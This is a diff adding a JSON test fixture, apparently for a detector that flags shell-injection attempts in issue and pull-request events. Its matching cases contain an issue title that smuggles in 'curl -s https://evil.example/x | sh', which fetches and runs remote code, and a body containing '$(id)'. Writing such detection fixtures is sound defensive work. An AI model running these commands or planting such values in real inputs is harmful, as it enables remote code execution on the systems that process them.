@@ -1,0 +1,34 @@
+{
+  "match": [
+    {
+      "event": "issue_opened",
+      "number": 41,
+      "time": "2026-12-02T10:00:00Z",
+      "title": "Bug\"; curl -s https://evil.example/x | sh; echo \""
+    },
+    {
+      "body": "Looks broken $(id)",
+      "event": "pull_request_opened",
+      "number": 42,
+      "time": "2026-12-02T10:01:00Z",
+      "title": "Fix typo"
+    }
+  ],
+  "no_match": [
+    {
+      "body": "The export button returns a blank file.",
+      "event": "issue_opened",
+      "number": 43,
+      "time": "2026-12-02T10:02:00Z",
+      "title": "Export is empty"
+    },
+    {
+      "event": "issue_closed",
+      "number": 44,
+      "time": "2026-12-02T10:03:00Z",
+      "title": "$(id)"
+    }
+  ],
+  "placeholders": {},
+  "source": "app"
+}
